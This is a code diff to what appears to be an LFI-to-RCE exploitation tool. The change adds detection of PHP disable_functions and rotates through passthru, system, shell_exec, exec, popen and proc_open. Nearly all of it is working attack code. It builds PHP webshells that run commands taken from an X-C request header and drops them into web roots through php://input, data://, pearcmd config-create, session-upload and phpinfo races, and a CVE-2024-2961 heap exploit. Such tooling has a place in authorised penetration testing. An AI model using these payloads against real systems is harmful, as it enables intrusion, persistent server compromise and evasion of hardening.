@@ -200,6 +200,11 @@ def _interactive_loop(handler, logger):
 class BaseRceHandler:
     """Base class for os-shell RCE handlers."""
 
+    EXEC_FUNCS = [
+        'passthru', 'system', 'shell_exec',
+        'exec', 'popen', 'proc_open',
+    ]
+
     def __init__(self, config, http_client, finding, parts, inject_idx):
         self.config = config
         self.client = http_client
@@ -209,6 +214,100 @@ class BaseRceHandler:
         self.logger = config.logger
         self.prefix_marker = random_string()
         self.suffix_marker = random_string()
+        self._disabled_funcs = None
+        self._exec_func = None
+
+    def _detect_disabled_functions(self):
+        """Return cached set of disabled function names."""
+        if self._disabled_funcs is not None:
+            return self._disabled_funcs
+        self._disabled_funcs = set()
+        return self._disabled_funcs
+
+    def _probe_disable_functions(self, php_exec_fn):
+        """Probe disable_functions via ini_get.
+
+        *php_exec_fn* is a callable(php_code) -> response_body_str
+        that evaluates arbitrary PHP and returns the output text.
+        Returns a set of lowercase disabled function names.
+        """
+        if self._disabled_funcs is not None:
+            return self._disabled_funcs
+
+        marker = random_string()
+        php = (f'echo "{marker}";'
+               f'echo ini_get("disable_functions");'
+               f'echo "{marker}";')
+        body = php_exec_fn(php)
+        if body and marker in body:
+            m = re.search(
+                re.escape(marker) + r'(.*?)' + re.escape(marker),
+                body, re.DOTALL)
+            if m:
+                raw = m.group(1).strip()
+                if raw:
+                    funcs = {f.strip().lower()
+                             for f in raw.split(',')}
+                    self._disabled_funcs = funcs
+                    disabled_exec = [
+                        f for f in self.EXEC_FUNCS
+                        if f in funcs]
+                    if disabled_exec:
+                        self.logger.info(
+                            f"disable_functions detected: "
+                            f"{', '.join(disabled_exec)}")
+                    return self._disabled_funcs
+        self._disabled_funcs = set()
+        return self._disabled_funcs
+
+    def _get_available_exec_funcs(self):
+        """Return ordered list of exec functions not in disable_functions."""
+        disabled = self._detect_disabled_functions()
+        if not disabled:
+            return list(self.EXEC_FUNCS)
+        available = [f for f in self.EXEC_FUNCS
+                     if f not in disabled]
+        if not available:
+            self.logger.warning(
+                "all exec functions appear disabled")
+        return available
+
+    @staticmethod
+    def _php_exec_code(func_name, cmd_expr):
+        """Generate PHP code to execute a command with the given function.
+
+        *cmd_expr* is a PHP expression that evaluates to the command
+        string (e.g. ``hex2bin("...")``, ``$_SERVER['HTTP_X_C']``).
+        Returns a PHP statement string (no trailing semicolon).
+        """
+        if func_name in ('passthru', 'system'):
+            return f'{func_name}({cmd_expr})'
+        if func_name == 'shell_exec':
+            return f'echo shell_exec({cmd_expr})'
+        if func_name == 'exec':
+            return (f'exec({cmd_expr},$o);'
+                    f'echo implode(chr(10),$o)')
+        if func_name == 'popen':
+            return (f'echo stream_get_contents('
+                    f'popen({cmd_expr},"r"))')
+        if func_name == 'proc_open':
+            return (
+                f'$p=proc_open({cmd_expr},'
+                f'array(1=>array("pipe","w"),'
+                f'2=>array("pipe","w")),$ps);'
+                f'echo stream_get_contents($ps[1]);'
+                f'proc_close($p)')
+        return f'{func_name}({cmd_expr})'
+
+    @staticmethod
+    def _php_webshell(prefix_marker, suffix_marker, func_name,
+                      cmd_expr):
+        """Build a full webshell PHP snippet."""
+        exec_code = BaseRceHandler._php_exec_code(
+            func_name, cmd_expr)
+        return (f'<?php echo"{prefix_marker}";'
+                f'{exec_code};'
+                f'echo"{suffix_marker}";die;?>')
 
     def _lfi_path(self, abs_path):
         """Prepend ``../`` traversal to an absolute path if needed.
@@ -324,13 +423,39 @@ class PhpInputHandler(BaseRceHandler):
                 "php://input os-shell requires GET injection "
                 "(POST body is used for PHP code)")
             return False
-        return super().setup()
+
+        def php_exec_fn(php):
+            code = f'<?php {php} ?>'
+            resp = self._send_lfi(
+                'php://input',
+                method_override='POST',
+                post_body=code)
+            if resp and resp != 'Q' and resp != '':
+                return resp.body
+            return None
+        self._probe_disable_functions(php_exec_fn)
+
+        for func_name in self._get_available_exec_funcs():
+            test_marker = random_string()
+            self._exec_func = func_name
+            output = self.execute(f'echo {test_marker}')
+            if output and test_marker in output:
+                self.logger.info(
+                    f'using {func_name}() for php://input',
+                    bold=True)
+                return True
+            self.logger.debug(
+                f'{func_name}: test failed')
+        return False
 
     def execute(self, cmd):
         hex_cmd = cmd.encode().hex()
+        exec_code = self._php_exec_code(
+            self._exec_func or 'passthru',
+            f'hex2bin("{hex_cmd}")')
         php_code = (
             f'<?php echo "{self.prefix_marker}";'
-            f'passthru(hex2bin("{hex_cmd}"));'
+            f'{exec_code};'
             f'echo "{self.suffix_marker}";die;?>')
 
         resp = self._send_lfi(
@@ -363,7 +488,6 @@ class CgiHandler(BaseRceHandler):
         self._use_input = False
 
     def setup(self):
-        test_marker = random_string()
         directives = list(self.INCLUDE_DIRECTIVES)
         if self._include_directive in directives:
             directives.remove(self._include_directive)
@@ -371,20 +495,20 @@ class CgiHandler(BaseRceHandler):
 
         for directive in directives:
             self._include_directive = directive
-            self._use_input = False
-            output = self.execute(f'echo {test_marker}')
-            if output and test_marker in output:
-                if directive != directives[0]:
-                    self.logger.info(
-                        f"CGI RCE via {directive}", bold=True)
-                return True
-            self._use_input = True
-            output = self.execute(f'echo {test_marker}')
-            if output and test_marker in output:
-                self.logger.info(
-                    f"CGI RCE via php://input ({directive})",
-                    bold=True)
-                return True
+            for use_input in (False, True):
+                self._use_input = use_input
+                for func_name in self._get_available_exec_funcs():
+                    self._exec_func = func_name
+                    test_marker = random_string()
+                    output = self.execute(f'echo {test_marker}')
+                    if output and test_marker in output:
+                        mode = ('php://input'
+                                if use_input else 'data://')
+                        self.logger.info(
+                            f"CGI RCE via {mode} "
+                            f"({directive}, {func_name})",
+                            bold=True)
+                        return True
         return False
 
     def _build_cgi_query(self, value, need_url_include=False):
@@ -411,9 +535,12 @@ class CgiHandler(BaseRceHandler):
 
     def _execute_data(self, cmd, base_url):
         hex_cmd = cmd.encode().hex()
+        exec_code = self._php_exec_code(
+            self._exec_func or 'passthru',
+            f'hex2bin("{hex_cmd}")')
         php_code = (
             f'<?php echo"{self.prefix_marker}";'
-            f'passthru(hex2bin("{hex_cmd}"));'
+            f'{exec_code};'
             f'echo"{self.suffix_marker}";die;?>')
         b64 = base64.b64encode(php_code.encode()).decode()
         safe_b64 = (b64.replace('+', '%2B')
@@ -435,9 +562,12 @@ class CgiHandler(BaseRceHandler):
 
     def _execute_input(self, cmd, base_url):
         hex_cmd = cmd.encode().hex()
+        exec_code = self._php_exec_code(
+            self._exec_func or 'passthru',
+            f'hex2bin("{hex_cmd}")')
         php_code = (
             f'<?php echo"{self.prefix_marker}";'
-            f'passthru(hex2bin("{hex_cmd}"));'
+            f'{exec_code};'
             f'echo"{self.suffix_marker}";die;?>')
 
         query = self._build_cgi_query(
@@ -464,11 +594,27 @@ class CgiHandler(BaseRceHandler):
 
 class DataWrapperHandler(BaseRceHandler):
 
+    def setup(self):
+        for func_name in self._get_available_exec_funcs():
+            self._exec_func = func_name
+            test_marker = random_string()
+            output = self.execute(f'echo {test_marker}')
+            if output and test_marker in output:
+                self.logger.info(
+                    f'using {func_name}() for data://',
+                    bold=True)
+                return True
+            self.logger.debug(f'{func_name}: test failed')
+        return False
+
     def execute(self, cmd):
         hex_cmd = cmd.encode().hex()
+        exec_code = self._php_exec_code(
+            self._exec_func or 'passthru',
+            f'hex2bin("{hex_cmd}")')
         php_code = (
             f'<?php echo "{self.prefix_marker}";'
-            f'passthru(hex2bin("{hex_cmd}"));'
+            f'{exec_code};'
             f'echo "{self.suffix_marker}";die;?>')
         b64 = base64.b64encode(php_code.encode()).decode()
         safe_b64 = (b64.replace('+', '%2B')
@@ -511,52 +657,83 @@ class PearcmdHandler(BaseRceHandler):
             path = path[:-len(ext)]
         return path
 
+    @staticmethod
+    def _pearcmd_webshell(prefix_marker, suffix_marker,
+                          func_name):
+        """Build a pearcmd-compatible webshell using <?= short tags."""
+        cmd_expr = "$_SERVER['HTTP_X_C']"
+        if func_name in ('passthru', 'system'):
+            exec_tag = f'<?={func_name}({cmd_expr})?>'
+        elif func_name == 'shell_exec':
+            exec_tag = f'<?=shell_exec({cmd_expr})?>'
+        elif func_name == 'exec':
+            exec_tag = (
+                f'<?php exec({cmd_expr},$o);'
+                f'echo implode(chr(10),$o);?>')
+        elif func_name == 'popen':
+            exec_tag = (
+                f'<?=stream_get_contents('
+                f'popen({cmd_expr},"r"))?>')
+        elif func_name == 'proc_open':
+            exec_tag = (
+                f'<?php $p=proc_open({cmd_expr},'
+                f'array(1=>array("pipe","w"),'
+                f'2=>array("pipe","w")),$ps);'
+                f'echo stream_get_contents($ps[1]);'
+                f'proc_close($p);?>')
+        else:
+            exec_tag = f'<?={func_name}({cmd_expr})?>'
+        return (f'<?="{prefix_marker}"?>'
+                f'{exec_tag}'
+                f'<?="{suffix_marker}"?>')
+
     def setup(self):
         if not self._pearcmd_path:
             self.logger.debug(
                 "pearcmd: no pearcmd_path in finding metadata")
             return False
 
-        shell_name = f'bttea_os_{random_string()}.php'
-        self._shell_path = f'{self._shell_dir}/{shell_name}'
-        self._shell_include_path = self._lfi_path(self._shell_path)
+        for func_name in self._get_available_exec_funcs():
+            shell_name = f'bttea_os_{random_string()}.php'
+            self._shell_path = f'{self._shell_dir}/{shell_name}'
+            self._shell_include_path = self._lfi_path(
+                self._shell_path)
 
-        # Webshell reads command from X-C header using <?= short
-        # tags — PHP argv does NOT url-decode %0A, so <?php%0A fails.
-        # <?= needs no whitespace after the opening tag.
-        php_code = (
-            f"<?=\"{self.prefix_marker}\"?>"
-            f"<?=passthru($_SERVER['HTTP_X_C'])?>"
-            f"<?=\"{self.suffix_marker}\"?>")
+            php_code = self._pearcmd_webshell(
+                self.prefix_marker, self.suffix_marker,
+                func_name)
 
-        argv_part = (f'+config-create+/{php_code}'
-                     f'+{self._shell_path}')
+            argv_part = (f'+config-create+/{php_code}'
+                         f'+{self._shell_path}')
 
-        self.logger.debug(
-            f"writing os-shell webshell to {self._shell_path}")
-
-        resp = self._send_pearcmd(argv_part)
-        if resp == 'Q' or resp is None:
             self.logger.debug(
-                "pearcmd config-create request returned no response")
-            return False
+                f"writing os-shell webshell to "
+                f"{self._shell_path} ({func_name})")
 
-        # Test by executing a command
-        test_marker = random_string()
-        output = self.execute(f'echo {test_marker}')
-        if output is None:
-            self.logger.debug(
-                f"webshell at '{self._shell_path}' did not "
-                f"return expected output")
-            if resp.body:
+            resp = self._send_pearcmd(argv_part)
+            if resp == 'Q':
+                return False
+            if resp is None:
                 self.logger.debug(
-                    f"config-create response: {resp.body[:300]}")
-            return False
-        if test_marker not in output:
+                    "pearcmd config-create returned no response")
+                continue
+
+            test_marker = random_string()
+            output = self.execute(f'echo {test_marker}')
+            if output and test_marker in output:
+                self._exec_func = func_name
+                self.logger.info(
+                    f'pearcmd os-shell using {func_name}()',
+                    bold=True)
+                return True
+
             self.logger.debug(
-                f"webshell echo test failed, got: {output[:300]}")
-            return False
-        return True
+                f'{func_name}: webshell test failed')
+            self.execute(f'rm -f {self._shell_path}')
+
+        self._shell_path = None
+        self._shell_include_path = None
+        return False
 
     def cleanup(self):
         if self._shell_path:
@@ -640,22 +817,30 @@ class SessionNoCleanupHandler(BaseRceHandler):
                 f"extension, include() appends '{self.config.suffix_ext}'")
             return False
 
-        self._session_id = 'bttealfi' + random_string()
-        self._session_file = self._lfi_path(
-            f'{self._save_path}/sess_{self._session_id}')
+        for func_name in self._get_available_exec_funcs():
+            self._session_id = 'bttealfi' + random_string()
+            self._session_file = self._lfi_path(
+                f'{self._save_path}/sess_{self._session_id}')
 
-        php_code = (
-            f'<?php echo"{self.prefix_marker}";'
-            f'passthru($_SERVER["HTTP_X_C"]);'
-            f'echo"{self.suffix_marker}";die;?>')
+            php_code = self._php_webshell(
+                self.prefix_marker, self.suffix_marker,
+                func_name, '$_SERVER["HTTP_X_C"]')
 
-        if not self._upload_session(php_code):
-            return False
+            if not self._upload_session(php_code):
+                continue
 
-        test_marker = random_string()
-        output = self.execute(f'echo {test_marker}')
-        if output and test_marker in output:
-            return True
+            test_marker = random_string()
+            output = self.execute(f'echo {test_marker}')
+            if output and test_marker in output:
+                self._exec_func = func_name
+                self.logger.info(
+                    f'session no-cleanup using {func_name}()',
+                    bold=True)
+                return True
+            self.logger.debug(
+                f'{func_name}: session test failed')
+
+        self._session_file = None
         return False
 
     def execute(self, cmd):
@@ -785,15 +970,6 @@ class SessionRaceHandler(BaseRceHandler):
         except (OSError, socket.timeout):
             pass
 
-        webshell_code = (
-            f'<?php echo"{self.prefix_marker}";'
-            f'passthru($_SERVER["HTTP_X_C"]);'
-            f'echo"{self.suffix_marker}";die;?>')
-        webshell_b64 = base64.b64encode(
-            webshell_code.encode()).decode()
-
-        setup_marker = random_string()
-
         if self.config.os_type == 'windows':
             shell_dirs = self.SHELL_DIRS_WINDOWS
         else:
@@ -801,46 +977,56 @@ class SessionRaceHandler(BaseRceHandler):
         if self._save_path not in shell_dirs:
             shell_dirs = [self._save_path] + shell_dirs
 
-        for shell_dir in shell_dirs:
-            shell_path = f'{shell_dir}/{self._shell_name}'
-            self.logger.debug(
-                f"writing webshell to {shell_path} via "
-                f"session race")
+        for func_name in self._get_available_exec_funcs():
+            webshell_code = self._php_webshell(
+                self.prefix_marker, self.suffix_marker,
+                func_name, '$_SERVER["HTTP_X_C"]')
+            webshell_b64 = base64.b64encode(
+                webshell_code.encode()).decode()
 
-            # PHP code that writes the webshell and echoes a marker
-            dropper = (
-                f'<?php '
-                f'file_put_contents("{shell_path}",'
-                f'base64_decode("{webshell_b64}"));'
-                f'echo "{setup_marker}";'
-                f'?>')
+            setup_marker = random_string()
 
-            won = self._race_to_include(
-                dropper, setup_marker)
-            if won == 'Q':
-                return False
-            if won == 'read_only':
-                self.logger.info(
-                    "session upload progress: target reads file "
-                    "content but does not execute PHP code "
-                    "(file_get_contents, not include)")
-                return False
-            if not won:
-                continue
-
-            # Verify the webshell works
-            self._shell_real_path = shell_path
-            self._shell_path = self._lfi_path(shell_path)
-            test_marker = random_string()
-            output = self.execute(f'echo {test_marker}')
-            if output and test_marker in output:
+            for shell_dir in shell_dirs:
+                self._shell_name = (
+                    f'bttea_os_{random_string()}.php')
+                shell_path = f'{shell_dir}/{self._shell_name}'
                 self.logger.debug(
-                    f"persistent webshell verified at "
-                    f"{shell_path}")
-                self._won_attempt = won
-                return True
-            self._shell_path = None
-            self._shell_real_path = None
+                    f"writing webshell to {shell_path} via "
+                    f"session race ({func_name})")
+
+                dropper = (
+                    f'<?php '
+                    f'file_put_contents("{shell_path}",'
+                    f'base64_decode("{webshell_b64}"));'
+                    f'echo "{setup_marker}";'
+                    f'?>')
+
+                won = self._race_to_include(
+                    dropper, setup_marker)
+                if won == 'Q':
+                    return False
+                if won == 'read_only':
+                    self.logger.info(
+                        "session upload progress: target reads "
+                        "file content but does not execute PHP "
+                        "code (file_get_contents, not include)")
+                    return False
+                if not won:
+                    continue
+
+                self._shell_real_path = shell_path
+                self._shell_path = self._lfi_path(shell_path)
+                test_marker = random_string()
+                output = self.execute(f'echo {test_marker}')
+                if output and test_marker in output:
+                    self._exec_func = func_name
+                    self.logger.info(
+                        f"session race webshell using "
+                        f"{func_name}()", bold=True)
+                    self._won_attempt = won
+                    return True
+                self._shell_path = None
+                self._shell_real_path = None
 
         self.logger.debug(
             "failed to write persistent webshell via "
@@ -1049,15 +1235,6 @@ class PhpinfoRaceHandler(BaseRceHandler):
             self.logger.debug("phpinfo race: no --phpinfo URL")
             return False
 
-        webshell_code = (
-            f'<?php echo"{self.prefix_marker}";'
-            f'passthru($_SERVER["HTTP_X_C"]);'
-            f'echo"{self.suffix_marker}";die;?>')
-        webshell_b64 = base64.b64encode(
-            webshell_code.encode()).decode()
-
-        setup_marker = random_string()
-
         rc = RaceConditionTechnique(cfg, self.client)
 
         if cfg.os_type == 'windows':
@@ -1065,116 +1242,142 @@ class PhpinfoRaceHandler(BaseRceHandler):
         else:
             shell_dirs = list(self.SHELL_DIRS_LINUX)
 
-        for shell_dir in shell_dirs:
-            shell_path = f'{shell_dir}/{self._shell_name}'
-            self.logger.debug(
-                f"writing webshell to {shell_path} via "
-                f"phpinfo race")
+        for func_name in self._get_available_exec_funcs():
+            webshell_code = self._php_webshell(
+                self.prefix_marker, self.suffix_marker,
+                func_name, '$_SERVER["HTTP_X_C"]')
+            webshell_b64 = base64.b64encode(
+                webshell_code.encode()).decode()
 
-            dropper = (
-                f'<?php '
-                f'file_put_contents("{shell_path}",'
-                f'base64_decode("{webshell_b64}"));'
-                f'echo "{setup_marker}";'
-                f'?>')
+            setup_marker = random_string()
 
-            parsed = ParsedURL(cfg.phpinfo)
-            raw = cfg.phpinfo_req
-            extra_post = raw.get('data', '') if raw else ''
-            boundary = f'BTteaLFI{random_string()}'
-            body = rc._build_phpinfo_multipart(
-                boundary, dropper, extra_post)
-            body_bytes = body.encode()
+            for shell_dir in shell_dirs:
+                self._shell_name = (
+                    f'bttea_os_{random_string()}.php')
+                shell_path = f'{shell_dir}/{self._shell_name}'
+                self.logger.debug(
+                    f"writing webshell to {shell_path} via "
+                    f"phpinfo race ({func_name})")
 
-            uri = parsed.uri
-            query = parsed.query or ''
-            if query:
-                uri += '?' + query
-            header_padding = rc.HEADER_PADDING
-            pad = 'A' * header_padding if header_padding else ''
+                dropper = (
+                    f'<?php '
+                    f'file_put_contents("{shell_path}",'
+                    f'base64_decode("{webshell_b64}"));'
+                    f'echo "{setup_marker}";'
+                    f'?>')
 
-            cookie_line = 'PHPSESSID=bttealfi'
-            if pad and cfg.os_type != 'windows':
-                cookie_line += f'; pad={pad}'
-            if raw and raw.get('cookie'):
-                cookie_line = f'{raw["cookie"]}; {cookie_line}'
-            elif cfg.target.cookie:
-                cookie_line = f'{cfg.target.cookie}; {cookie_line}'
+                parsed = ParsedURL(cfg.phpinfo)
+                raw = cfg.phpinfo_req
+                extra_post = (raw.get('data', '')
+                              if raw else '')
+                boundary = f'BTteaLFI{random_string()}'
+                body = rc._build_phpinfo_multipart(
+                    boundary, dropper, extra_post)
+                body_bytes = body.encode()
 
-            extra_hdrs = ''
-            if raw:
-                for k, v in raw.get('headers', {}).items():
-                    lk = k.lower()
-                    if lk in ('content-type', 'content-length',
-                               'host', 'cookie', 'connection'):
-                        continue
-                    extra_hdrs += f"{k}: {v}\r\n"
-            for i in range(rc.EXTRA_HEADERS):
-                extra_hdrs += f"X-Pad-{i}: {pad}\r\n"
+                uri = parsed.uri
+                query = parsed.query or ''
+                if query:
+                    uri += '?' + query
+                header_padding = rc.HEADER_PADDING
+                pad = ('A' * header_padding
+                       if header_padding else '')
 
-            if pad:
-                pad_hdrs = (
-                    f"Accept: {pad}\r\n"
-                    f"Accept-Language: {pad}\r\n"
-                    f"User-Agent: {pad}\r\n"
-                    f"Pragma: {pad}\r\n"
-                    f"Referer: http://{parsed.netloc}/{pad}\r\n"
-                    f"Cache-Control: {pad}\r\n"
-                    f"Accept-Charset: {pad}\r\n"
-                    f"Accept-Encoding: {pad}\r\n"
+                cookie_line = 'PHPSESSID=bttealfi'
+                if pad and cfg.os_type != 'windows':
+                    cookie_line += f'; pad={pad}'
+                if raw and raw.get('cookie'):
+                    cookie_line = (
+                        f'{raw["cookie"]}; {cookie_line}')
+                elif cfg.target.cookie:
+                    cookie_line = (
+                        f'{cfg.target.cookie}; {cookie_line}')
+
+                extra_hdrs = ''
+                if raw:
+                    for k, v in raw.get('headers', {}).items():
+                        lk = k.lower()
+                        if lk in ('content-type',
+                                   'content-length',
+                                   'host', 'cookie',
+                                   'connection'):
+                            continue
+                        extra_hdrs += f"{k}: {v}\r\n"
+                for i in range(rc.EXTRA_HEADERS):
+                    extra_hdrs += f"X-Pad-{i}: {pad}\r\n"
+
+                if pad:
+                    pad_hdrs = (
+                        f"Accept: {pad}\r\n"
+                        f"Accept-Language: {pad}\r\n"
+                        f"User-Agent: {pad}\r\n"
+                        f"Pragma: {pad}\r\n"
+                        f"Referer: http://{parsed.netloc}"
+                        f"/{pad}\r\n"
+                        f"Cache-Control: {pad}\r\n"
+                        f"Accept-Charset: {pad}\r\n"
+                        f"Accept-Encoding: {pad}\r\n"
+                    )
+                else:
+                    pad_hdrs = ''
+
+                if pad and cfg.os_type != 'windows':
+                    pad_query = (
+                        f"{'&' if query else '?'}pad={pad}")
+                else:
+                    pad_query = ''
+
+                headers = (
+                    f"POST {uri}{pad_query} "
+                    f"HTTP/1.1\r\n"
+                    f"Host: {parsed.netloc}\r\n"
+                    f"Cookie: {cookie_line}\r\n"
+                    f"{pad_hdrs}"
+                    f"{extra_hdrs}"
+                    f"Content-Type: multipart/form-data; "
+                    f"boundary={boundary}\r\n"
+                    f"Content-Length: {len(body_bytes)}\r\n"
+                    f"Connection: close\r\n"
+                    f"\r\n"
                 )
-            else:
-                pad_hdrs = ''
+                req_bytes = headers.encode() + body_bytes
 
-            if pad and cfg.os_type != 'windows':
-                pad_query = f"{'&' if query else '?'}pad={pad}"
-            else:
-                pad_query = ''
-
-            headers = (
-                f"POST {uri}{pad_query} "
-                f"HTTP/1.1\r\n"
-                f"Host: {parsed.netloc}\r\n"
-                f"Cookie: {cookie_line}\r\n"
-                f"{pad_hdrs}"
-                f"{extra_hdrs}"
-                f"Content-Type: multipart/form-data; "
-                f"boundary={boundary}\r\n"
-                f"Content-Length: {len(body_bytes)}\r\n"
-                f"Connection: close\r\n"
-                f"\r\n"
-            )
-            req_bytes = headers.encode() + body_bytes
-
-            self.logger.debug(
-                "calibrating tmp_name offset for dropper...")
-            offset, _tmp_dir = rc._calibrate_offset(parsed, req_bytes)
-            if offset is None:
                 self.logger.debug(
-                    "could not find tmp_name in phpinfo response")
-                return False
+                    "calibrating tmp_name offset for "
+                    "dropper...")
+                offset, _tmp_dir = rc._calibrate_offset(
+                    parsed, req_bytes)
+                if offset is None:
+                    self.logger.debug(
+                        "could not find tmp_name in "
+                        "phpinfo response")
+                    return False
 
-            won = self._race_dropper(
-                rc, parsed, req_bytes, offset, setup_marker,
-                dropper)
-            if won == 'Q':
-                return False
-            if not won:
-                continue
+                won = self._race_dropper(
+                    rc, parsed, req_bytes, offset,
+                    setup_marker, dropper)
+                if won == 'Q':
+                    return False
+                if not won:
+                    continue
 
-            self._shell_real_path = shell_path
-            self._shell_path = self._lfi_path(shell_path)
-            test_marker = random_string()
-            output = self.execute(f'echo {test_marker}')
-            if output and test_marker in output:
-                self.logger.debug(
-                    f"persistent webshell verified at {shell_path}")
-                return True
-            self._shell_path = None
-            self._shell_real_path = None
+                self._shell_real_path = shell_path
+                self._shell_path = self._lfi_path(shell_path)
+                test_marker = random_string()
+                output = self.execute(
+                    f'echo {test_marker}')
+                if output and test_marker in output:
+                    self._exec_func = func_name
+                    self.logger.info(
+                        f"phpinfo race webshell using "
+                        f"{func_name}()", bold=True)
+                    return True
+                self._shell_path = None
+                self._shell_real_path = None
 
         self.logger.debug(
-            "failed to write persistent webshell via phpinfo race")
+            "failed to write persistent webshell via "
+            "phpinfo race")
         return False
 
     def _race_dropper(self, rc, parsed, req_bytes, offset, marker,
@@ -1738,7 +1941,8 @@ class PhpFilterHandler(BaseRceHandler):
     quote-escaping issues (magic_quotes, WAF).
     """
 
-    EXEC_FUNCS = ['passthru', 'system', 'shell_exec', 'exec']
+    EXEC_FUNCS = ['passthru', 'system', 'shell_exec', 'exec',
+                   'popen', 'proc_open']
 
     def __init__(self, *args, **kwargs):
         super().__init__(*args, **kwargs)
@@ -1865,16 +2069,8 @@ class PhpFilterHandler(BaseRceHandler):
         suf = self._chr_expr(self.suffix_marker)
         k = self._cmd_key
 
-        if func_name == 'exec':
-            exec_part = (
-                f'exec(hex2bin($_POST[{k}]),$o);'
-                f'echo implode(chr(10),$o)')
-        elif func_name == 'shell_exec':
-            exec_part = (
-                f'echo shell_exec(hex2bin($_POST[{k}]))')
-        else:
-            exec_part = (
-                f'{func_name}(hex2bin($_POST[{k}]))')
+        cmd_expr = f'hex2bin($_POST[{k}])'
+        exec_part = self._php_exec_code(func_name, cmd_expr)
 
         eval_code = f'echo {pre};{exec_part};echo {suf};die;'
         cmd_hex = cmd.encode().hex()
@@ -2582,38 +2778,45 @@ class Cve2024_2961Handler(BaseRceHandler):
         return all_combos
 
     def _try_webshell_mode(self, all_combos):
-        self._shell_name = _random_shell_name() + '.php'
-        shell_code = (
-            f'<?php echo"{self.prefix_marker}";'
-            f'passthru(hex2bin($_SERVER["HTTP_X_C"]));'
-            f'echo"{self.suffix_marker}";die;?>'
-        )
-
-        # Build list of web root candidates
         candidates = self._web_root_candidates()
         if not candidates:
             self.logger.info(
                 'no web root candidates to try')
             return False
 
-        for web_root in candidates:
-            self.logger.info(f'trying web root: {web_root}')
-            write_cmd = (
-                f"echo -n '{shell_code}' > "
-                f"{web_root}/{self._shell_name}"
+        for func_name in self._get_available_exec_funcs():
+            self._shell_name = _random_shell_name() + '.php'
+            exec_code = self._php_exec_code(
+                func_name,
+                'hex2bin($_SERVER["HTTP_X_C"])')
+            shell_code = (
+                f'<?php echo"{self.prefix_marker}";'
+                f'{exec_code};'
+                f'echo"{self.suffix_marker}";die;?>'
             )
 
-            EXPLOIT_ROUNDS = 10
-            for rnd in range(EXPLOIT_ROUNDS):
-                for heap_addr, symbols in all_combos:
-                    for layout in self.HEAP_LAYOUTS:
-                        for pad in (20, 30, 40):
-                            ok = self._attempt_exploit(
-                                heap_addr, symbols, layout, pad,
-                                write_cmd, web_root)
-                            if ok:
-                                self._web_root = web_root
-                                return True
+            for web_root in candidates:
+                self.logger.info(
+                    f'trying web root: {web_root} '
+                    f'({func_name})')
+                write_cmd = (
+                    f"echo -n '{shell_code}' > "
+                    f"{web_root}/{self._shell_name}"
+                )
+
+                EXPLOIT_ROUNDS = 10
+                for rnd in range(EXPLOIT_ROUNDS):
+                    for heap_addr, symbols in all_combos:
+                        for layout in self.HEAP_LAYOUTS:
+                            for pad in (20, 30, 40):
+                                ok = self._attempt_exploit(
+                                    heap_addr, symbols,
+                                    layout, pad,
+                                    write_cmd, web_root)
+                                if ok:
+                                    self._exec_func = func_name
+                                    self._web_root = web_root
+                                    return True
 
         self._shell_name = None
         return False
